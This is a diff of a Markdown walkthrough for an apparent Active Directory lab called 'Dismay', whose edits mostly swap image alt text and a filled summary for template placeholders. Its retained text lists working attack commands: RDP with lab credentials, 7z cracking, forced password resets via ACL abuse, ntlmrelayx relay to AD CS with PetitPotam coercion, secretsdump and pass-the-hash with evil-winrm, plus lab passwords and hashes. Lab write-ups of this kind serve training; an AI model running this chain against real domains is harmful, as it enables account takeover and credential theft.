@@ -1,6 +1,6 @@
 ---
 title: Dismay Walkthrough
-description: "Dismay lab walkthrough: Recycle Bin loot over RDP, a cracked 7z archive, an AD ACL chain (ForcePasswordChange, GenericAll, AddMember), then ADCS ESC8 relay with PetitPotam to dump the domain."
+description: "Dismay lab walkthrough"
 date: 2026-12-21 12:00:00 +0000
 categories: [Active Directory, Windows Hacking, ]
 tags: [Web Enumeration, Windows, Credential Harvesting, Password Spraying, Lateral Movement]
@@ -10,7 +10,7 @@ render_with_liquid: false
 
 ## What are we given with
 
-![What are we given with - Dismay walkthrough, screenshot 1](image.png){: width="459" height="482" }
+![alt text](image.png)
 
 ### Credentials
 
@@ -28,21 +28,17 @@ render_with_liquid: false
 
 ## Machine Specific Summary
 
-* [ ] Nmap the three hosts: `Nexus` (workstation), `DC2` and `DC1`.
+* [ ] Nmap the target
+   * [ ] 
 * [ ] Enumeration
-    * [ ] `Nexus`: HTTP, SMB and RDP with the given credentials (`xiao.ge`).
+    * [ ] HTTP
+        * [ ] WHAT YOU FOUND ON THE WEBSITE.
+    * [ ] SMB
+        * [ ] WHAT YOU FOUND ON SMB.
 * [ ] Initial Access
-    * [ ] RDP to `Nexus` as `xiao.ge`.
-        * [ ] Restored the files in the Recycle Bin: user names, a user and password, and a password-protected 7z file.
-        * [ ] Copied the files to the `WsusContent` share and downloaded them with `smbclient`.
-    * [ ] Password spraying with the found credentials didn't work.
-    * [ ] Cracked the 7z file (`7z2john`) with a password found earlier: credentials for `guy.rookie` and `svc_scanner`, valid on DC1 and DC2.
+    * [ ] HOW YOU GOT THE FIRST SHELL.
 * [ ] Privilege Escalation
-    * [ ] Bloodhound: `Guy.Rookie` has `ForcePasswordChange` over `Jena.Yamazaki`, so reset that account's password.
-    * [ ] `Jena.Yamazaki` has `GenericAll` over `Mike.Silver`: targeted Kerberoasting failed, a password change worked.
-    * [ ] `Mike.Silver` has `AddMember` over `Shares_operators`, so added `mike.silver` to the group.
-    * [ ] ADCS ESC8: `certipy-ad find`, then `ntlmrelayx` to the certificate web enrollment and PetitPotam against DC1 gave `DC1$` credentials.
-    * [ ] `impacket-secretsdump` as `DC1$` dumped the Administrator hash, then `evil-winrm` as Administrator.
+    * [ ] HOW YOU GOT ADMINISTRATOR OR ROOT.
 
 ---
 
@@ -55,15 +51,15 @@ for i in 10.1.243.164 10.1.129.178 10.1.169.157; do nxc smb $i --generate-hosts-
 cat host.txt
 ```
 
-![Prepare Hosts File - Dismay walkthrough, screenshot 2](image-1.png){: width="947" height="314" }
+![alt text](image-1.png)
 
-![Prepare Hosts File - Dismay walkthrough, screenshot 3](image-2.png){: width="920" height="401" }
+![alt text](image-2.png)
 
 ### List all users
 
 For this the credentials should work. But we failed
 
-![List all users - Dismay walkthrough, screenshot 4](image-3.png){: width="948" height="281" }
+![alt text](image-3.png)
 
 ---
 
@@ -803,105 +799,105 @@ OS and Service detection performed. Please report any incorrect results at https
 
 #### Nexus HTTP
 
-![Nexus HTTP - Dismay walkthrough, screenshot 5](image-5.png){: width="1920" height="915" }
+![alt text](image-5.png)
 
 #### Nexus SMB
 
-![Nexus SMB - Dismay walkthrough, screenshot 6](image-4.png){: width="945" height="354" }
+![alt text](image-4.png)
 
 #### Nexus RDP
 
 ##### We got RDP access let's access it.
 
-![We got RDP access let's access it - Dismay walkthrough, screenshot 7](image-6.png){: width="945" height="133" }
+![alt text](image-6.png)
 
 ```
 xfreerdp3 /v:10.1.243.164:3389 /u:'xiao.ge' /p:'AmBZATVjnH4qo8H4' /cert:ignore
 ```
 
-![We got RDP access let's access it - Dismay walkthrough, screenshot 8](image-7.png){: width="938" height="300" }
+![alt text](image-7.png)
 
-![We got RDP access let's access it - Dismay walkthrough, screenshot 9](image-8.png){: width="1035" height="803" }
+![alt text](image-8.png)
 
 ##### In the Recycle bin found something
 
-![In the Recycle bin found something - Dismay walkthrough, screenshot 10](image-9.png){: width="1033" height="805" }
+![alt text](image-9.png)
 
 ##### Restoring all files
 
-![Restoring all files - Dismay walkthrough, screenshot 11](image-10.png){: width="1034" height="758" }
+![alt text](image-10.png)
 
 ##### Enumerating all files
 
 Found Potential users
 
-![Enumerating all files - Dismay walkthrough, screenshot 12](image-15.png){: width="939" height="766" }
+![at](image-15.png)
 
 Found Potential user and password
 
-![Enumerating all files - Dismay walkthrough, screenshot 13](image-16.png){: width="1023" height="794" }
+![alt](image-16.png)
 
 Found important Detials
 
-![Enumerating all files - Dismay walkthrough, screenshot 14](image-17.png){: width="1031" height="801" }
+![alt-tet](image-17.png)
 
 There is a zip file which is password protected.
 
-![Enumerating all files - Dismay walkthrough, screenshot 15](image-11.png){: width="1032" height="754" }
+![alt text](image-11.png)
 
 We need to exfilterate all files from `Nexus` to my local machine. Previously we got shares access which we have `read` access, let's copy those files on the shares and then dump all data via `smbclient`.
 
 Found all shares location. I will use `WsusContent` share for downloading the files.
 
-![Enumerating all files - Dismay walkthrough, screenshot 16](image-12.png){: width="1034" height="798" }
+![alt text](image-12.png)
 
 Successfully pasted the files in `WsusContent` share.
 
-![Enumerating all files - Dismay walkthrough, screenshot 17](image-13.png){: width="1016" height="734" }
+![alt text](image-13.png)
 
 Downloading the files in Kali Linux
 
-![Enumerating all files - Dismay walkthrough, screenshot 18](image-14.png){: width="700" height="246" }
+![alt text](image-14.png)
 
-![Enumerating all files - Dismay walkthrough, screenshot 19](image-18.png){: width="962" height="240" }
+![alt text](image-18.png)
 
 ##### Unzipping the 7zip file.
 
-![Unzipping the 7zip file - Dismay walkthrough, screenshot 20](image-19.png){: width="861" height="415" }
+![alt text](image-19.png)
 
 Newbie me i thought `zip2john` will work but `7z2john` saves the day.
 
-![Unzipping the 7zip file - Dismay walkthrough, screenshot 21](image-20.png){: width="952" height="258" }
+![alt text](image-20.png)
 
-![Unzipping the 7zip file - Dismay walkthrough, screenshot 22](image-21.png){: width="968" height="209" }
+![alt text](image-21.png)
 
 Failed - Pushed for further if no attack works we will try again.
 
-![Unzipping the 7zip file - Dismay walkthrough, screenshot 23](image-22.png){: width="765" height="236" }
+![alt text](image-22.png)
 
 ##### Let's move on with the Credentials 
 
 Password
 
-![Let's move on with the Credentials - Dismay walkthrough, screenshot 24](image-16.png){: width="1023" height="794" }
+![alt](image-16.png)
 
 Users
 
-![Let's move on with the Credentials - Dismay walkthrough, screenshot 25](image-24.png){: width="1374" height="469" }
+![alt text](image-24.png)
 
 Updated User list.
 
-![Let's move on with the Credentials - Dismay walkthrough, screenshot 26](image-23.png){: width="626" height="119" }
+![alt text](image-23.png)
 
 ##### Password Spraying
 
 Slight change i made a mistake and typed `marcus.v` instead it was `v.marcus`.
 
-![Password Spraying - Dismay walkthrough, screenshot 27](image-25.png){: width="840" height="40" }
+![alt text](image-25.png)
 
 Didn't work.
 
-![Password Spraying - Dismay walkthrough, screenshot 28](image-26.png){: width="955" height="891" }
+![alt text](image-26.png)
 
 ##### Let's move on to the cracking zip file
 
@@ -909,13 +905,13 @@ Rockyou.txt failed let's try the used password we encountered till now.
 
 We got the password for the zip file.
 
-![Let's move on to the cracking zip file - Dismay walkthrough, screenshot 29](image-27.png){: width="948" height="327" }
+![alt text](image-27.png)
 
-![Let's move on to the cracking zip file - Dismay walkthrough, screenshot 30](image-28.png){: width="704" height="449" }
+![alt text](image-28.png)
 
-![Let's move on to the cracking zip file - Dismay walkthrough, screenshot 31](image-29.png){: width="696" height="188" }
+![alt text](image-29.png)
 
-![Let's move on to the cracking zip file - Dismay walkthrough, screenshot 32](image-31.png){: width="902" height="683" }
+![alt text](image-31.png)
 
 #### here we got the following
 
@@ -924,27 +920,27 @@ user: guy.rookie, svc_scanner
 pass: O0Aco9FQJQ
 ```
 
-![here we got the following - Dismay walkthrough, screenshot 33](image-30.png){: width="737" height="539" }
+![alt text](image-30.png)
 
 BOOOOM!!! now we have confirmed credentials on DC2 and DC1
 
-![here we got the following - Dismay walkthrough, screenshot 34](image-32.png){: width="950" height="266" }
+![alt text](image-32.png)
 
-![here we got the following - Dismay walkthrough, screenshot 35](image-33.png){: width="947" height="163" }
+![alt text](image-33.png)
 
 ### Bloodhound Enumeration DC2 and DC2
 
 DC2 = ```bloodhound-python -u 'guy.rookie' -p 'O0Aco9FQJQ' -d 'dismay.hsm' -ns 10.1.129.178 -c ALL --zip --dns-tcp```
 
-![Bloodhound Enumeration DC2 and DC2 - Dismay walkthrough, screenshot 36](image-34.png){: width="945" height="442" }
+![alt text](image-34.png)
 
 DC1 = ```bloodhound-python -u 'guy.rookie' -p 'O0Aco9FQJQ' -d 'dismay.hsm' -ns 10.1.169.157 -c ALL --zip --dns-tcp```
 
-![Bloodhound Enumeration DC2 and DC2 - Dismay walkthrough, screenshot 37](image-35.png){: width="1017" height="436" }
+![alt text](image-35.png)
 
 #### `Guy.Rookie` has `ForcePasswordChange` rights over `Jena.Yamazaki`.
 
-![Guy.Rookie has ForcePasswordChange rights over Jena.Yamazaki - Dismay walkthrough, screenshot 38](image-36.png){: width="1603" height="750" }
+![alt text](image-36.png)
 
 ##### I will Change the user's password on both DC.
 
@@ -952,17 +948,17 @@ DC2
 
 ``` net rpc password "jena.yamazaki" "newP@ssword2022" -U "dismay.hsm"/"guy.rookie"%"O0Aco9FQJQ" -S 10.1.129.178 ```
 
-![I will Change the user's password on both DC - Dismay walkthrough, screenshot 39](image-37.png){: width="942" height="138" }
+![alt text](image-37.png)
 
 DC1
 
 ```net rpc password "jena.yamazaki" "newP@ssword2022" -U "dismay.hsm"/"guy.rookie"%"O0Aco9FQJQ" -S 10.1.169.157```
 
-![I will Change the user's password on both DC - Dismay walkthrough, screenshot 40](image-38.png){: width="940" height="115" }
+![alt text](image-38.png)
 
 #### `Jena.Yamazaki` has `GenericAll` rights over `Mike.Silver`.
 
-![Jena.Yamazaki has GenericAll rights over Mike.Silver - Dismay walkthrough, screenshot 41](image-39.png){: width="1612" height="688" }
+![alt text](image-39.png)
 
 We got with 2 options:
 * [ ] Targetted Kerberoasting
@@ -974,13 +970,13 @@ DC2
 
 ```targetedKerberoast -v -d 'DC2.dismay.hsm' -u 'guy.rookie' -p 'O0Aco9FQJQ'```
 
-![Targetted Kerberoasting - Dismay walkthrough, screenshot 42](image-41.png){: width="936" height="424" }
+![alt text](image-41.png)
 
 DC1
 
 ```targetedKerberoast -v -d 'DC1.dismay.hsm' -u 'guy.rookie' -p 'O0Aco9FQJQ'```
 
-![Targetted Kerberoasting - Dismay walkthrough, screenshot 43](image-40.png){: width="936" height="414" }
+![alt text](image-40.png)
 
 Targetted Kerberoasting Failed
 
@@ -990,21 +986,21 @@ DC2
 
 ```net rpc password "mike.silver" "newP@ssword2022" -U "dismay.hsm"/"jena.yamazaki"%"newP@ssword2022" -S 10.1.129.178```
 
-![Force Password Change was Successful - Dismay walkthrough, screenshot 44](image-43.png){: width="936" height="148" }
+![alt text](image-43.png)
 
 DC1
 
 ```net rpc password "mike.silver" "newP@ssword2022" -U "dismay.hsm"/"jena.yamazaki"%"newP@ssword2022" -S 10.1.169.157```
 
-![Force Password Change was Successful - Dismay walkthrough, screenshot 45](image-42.png){: width="936" height="124" }
+![alt text](image-42.png)
 
 #### `Mike.Silver` has `AddMember` rights over `Shares_operators` group.
 
-![Mike.Silver has AddMember rights over Shares_operators group - Dismay walkthrough, screenshot 46](image-44.png){: width="1608" height="747" }
+![alt text](image-44.png)
 
 As we can see there is no member in this group, so we add ourself in the group.
 
-![Mike.Silver has AddMember rights over Shares_operators group - Dismay walkthrough, screenshot 47](image-45.png){: width="763" height="692" }
+![alt text](image-45.png)
 
 ##### Adding ourself to the group
 
@@ -1012,53 +1008,53 @@ DC2
 
 ```net rpc group addmem "SHARES_OPERATORS" "mike.silver" -U "dismay.hsm"/"mike.silver"%"newP@ssword2022" -S 10.1.129.178```
 
-![Adding ourself to the group - Dismay walkthrough, screenshot 48](image-46.png){: width="948" height="150" }
+![alt text](image-46.png)
 
-![Adding ourself to the group - Dismay walkthrough, screenshot 49](image-48.png){: width="955" height="104" }
+![alt text](image-48.png)
 
 DC1
 
-![Adding ourself to the group - Dismay walkthrough, screenshot 50](image-47.png){: width="942" height="117" }
+![alt text](image-47.png)
 
-![Adding ourself to the group - Dismay walkthrough, screenshot 51](image-49.png){: width="955" height="104" }
+![alt text](image-49.png)
 
 ### Found Certificate Attacks
 
 Server is vulnerable to ESC8 Certificate Attack.
 
-For reference: [ESC8 Certificate Attack](https://www.hackingarticles.in/adcs-esc8-ntlm-relay-to-ad-cs-http-endpoints/)
+For reference ![ESC8 Certificate Attack](https://www.hackingarticles.in/adcs-esc8-ntlm-relay-to-ad-cs-http-endpoints/)
 
 ```certipy-ad find -u 'mike.silver@dismay.hsm' -p newP@ssword2022 -dc-ip 10.1.169.157 -vulnerable -enabled```
 
-![Found Certificate Attacks - Dismay walkthrough, screenshot 52](image-52.png){: width="965" height="439" }
+![alt text](image-52.png)
 
-![Found Certificate Attacks - Dismay walkthrough, screenshot 53](image-51.png){: width="916" height="628" }
+![alt text](image-51.png)
 
 #### Starting Certipy Relay
 
 ```impacket-ntlmrelayx -t http://10.1.129.178/certsrv/certfnsh.asp -smb2support --adcs --template DomainController```
 
-![Starting Certipy Relay - Dismay walkthrough, screenshot 54](image-54.png){: width="953" height="544" }
+![alt text](image-54.png)
 
 ```python3 PetitPotam.py  -u guy.rookie -p O0Aco9FQJQ 10.200.148.62 10.1.169.157```
 
-![Starting Certipy Relay - Dismay walkthrough, screenshot 55](image-53.png){: width="964" height="648" }
+![alt text](image-53.png)
 
-![Starting Certipy Relay - Dismay walkthrough, screenshot 56](image-55.png){: width="945" height="356" }
+![alt text](image-55.png)
 
-![Starting Certipy Relay - Dismay walkthrough, screenshot 57](image-56.png){: width="941" height="150" }
+![alt text](image-56.png)
 
 dc1$ creds found
 
-![Starting Certipy Relay - Dismay walkthrough, screenshot 58](image-57.png){: width="926" height="273" }
+![alt text](image-57.png)
 
 Ldap shell using certipy-ad
 
-![Starting Certipy Relay - Dismay walkthrough, screenshot 59](image-58.png){: width="795" height="302" }
+![alt text](image-58.png)
 
 Bloodhound
 
-![Starting Certipy Relay - Dismay walkthrough, screenshot 60](image-59.png){: width="1623" height="677" }
+![alt text](image-59.png)
 
 Secrets dumps via Impacket-SecretDumps
 
@@ -1113,22 +1109,22 @@ DC2$:des-cbc-md5:2f5d0191671ad61c
 
 Admin Credentials Found
 
-![Starting Certipy Relay - Dismay walkthrough, screenshot 61](image-60.png){: width="949" height="258" }
+![alt text](image-60.png)
 
 ```evil-winrm -i 10.1.169.157 -u Administrator -H 'b20bd68c786d847c122ed2b1e8ab60b0'```
 
-![Starting Certipy Relay - Dismay walkthrough, screenshot 62](image-61.png){: width="947" height="293" }
+![alt text](image-61.png)
 
 User.txt
 
-![Starting Certipy Relay - Dismay walkthrough, screenshot 63](image-62.png){: width="516" height="231" }
+![alt text](image-62.png)
 
-![Starting Certipy Relay - Dismay walkthrough, screenshot 64](image-63.png)
+![alt text](image-63.png)
 
 Root is in DC2
 
-![Starting Certipy Relay - Dismay walkthrough, screenshot 65](image-65.png){: width="943" height="268" }
+![alt text](image-65.png)
 
-![Starting Certipy Relay - Dismay walkthrough, screenshot 66](image-64.png){: width="622" height="351" }
+![alt text](image-64.png)
 
-![Starting Certipy Relay - Dismay walkthrough, screenshot 67](image-66.png){: width="705" height="300" }
+![alt text](image-66.png)
